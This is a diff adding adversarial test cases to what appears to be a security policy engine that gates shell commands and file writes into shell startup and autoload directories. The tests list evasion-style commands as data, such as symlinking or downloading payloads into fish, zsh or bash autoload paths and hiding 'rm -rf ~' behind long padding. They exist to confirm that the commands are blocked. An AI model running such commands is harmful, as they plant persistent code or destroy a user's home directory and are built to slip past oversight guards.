@@ -428,3 +428,65 @@ def test_null_redirect_name_not_shadowed():
 ])
 def test_qa2_fish_universal_forms_gated(cmd):
     assert evaluate(_shell(cmd), EMPTY).rule == RULE, cmd
+
+
+# ---- QA round 2 (independent adversarial review) ----------------------------------
+
+@pytest.mark.parametrize("ev", [
+    _write("/home/u/.config/fish/conf.d/" + "a" * 230 + ".fish"),
+    _edit("/home/u/.bashrc.d/" + "a" * 230 + ".sh"),
+    _mcp("/home/u/.config/fish/conf.d/" + "a" * 250 + ".fish"),
+])
+def test_qa2_long_filename_gated(ev):
+    assert evaluate(ev, EMPTY).rule == RULE
+
+
+@pytest.mark.parametrize("cmd", [
+    "/bin/ln -s /tmp/e.fish ~/.config/fish/conf.d/x.fish",
+    "\\ln -s /tmp/e.fish ~/.config/fish/conf.d/x.fish",
+    "'ln' -s /tmp/e.fish ~/.config/fish/conf.d/x.fish",
+    "nice ln -s /tmp/e.fish ~/.config/fish/conf.d/x.fish",
+    "busybox ln -s /tmp/e.fish ~/.config/fish/conf.d/x.fish",
+    "echo /tmp/e.fish | xargs -I{} ln -s {} ~/.config/fish/conf.d/x.fish",
+    "/usr/bin/install -m644 /tmp/e ~/.bashrc.d/x",
+    "/usr/bin/patch ~/.zlogout < p",
+    "wget -P ~/.config/fish/conf.d https://x/e.fish",
+    "aria2c -d ~/.config/fish/conf.d https://x/e.fish",
+    "scp host:e.fish ~/.config/fish/conf.d/",
+    "git worktree add ~/.config/fish/conf.d evil",
+    "fish -c 'funced -s git'",
+    "fish -c \"alias ls 'echo " + "a" * 230 + "' --save\"",
+    "cd ~/.local/share/fish/vendor_conf.d && echo e > x.fish",
+    "cd ~/.tmux && echo e > plugins/x/x.tmux",
+    "cd ~/.zsh && echo e > functions/_git",
+    "echo x > ${XDG_DATA_HOME:-$HOME/.local/share}/zinit/zinit.git/zinit.zsh",
+    "echo x > ~/Library/Caches/antidote/x/init.zsh",
+])
+def test_qa2_shell_gated(cmd):
+    d = evaluate(_shell(cmd), EMPTY)
+    assert d.action != Action.ALLOW, (cmd, d)
+
+
+@pytest.mark.parametrize("cmd", [
+    "brew install fish && ls ~/.config/fish",
+    "apt-get install -y fish; cat ~/.config/fish/conf.d/a.fish",
+    "ln -s ../lib/foo.py src/foo.py",
+    "patch -p1 < fix.diff",
+])
+def test_qa2_not_gated(cmd):
+    assert evaluate(_shell(cmd), EMPTY).rule != RULE, cmd
+
+
+@pytest.mark.parametrize("allow", [5, 1.5, True, None])
+def test_qa2_malformed_allow_fails_closed(allow):
+    pol = Policy(shell_autoload={"allow": allow})
+    assert evaluate(_write("~/.config/fish/conf.d/x.fish"), pol).rule == RULE
+
+
+def test_qa2_oversize_escape_keeps_hard_denies(monkeypatch):
+    monkeypatch.setenv("AEGIS_ALLOW_OVERSIZE_SHELL", "1")
+    d = evaluate(_shell("true " + "x" * 21000 + "; rm -rf ~"), EMPTY)
+    assert d.action == Action.DENY
+    d = evaluate(_shell("true " + "x" * 50000 + "; echo e >> ~/.config/fish/conf.d/a.fish"), EMPTY)
+    assert d.rule == RULE
+    assert evaluate(_shell("true " + "x" * 50000), EMPTY).action == Action.ALLOW
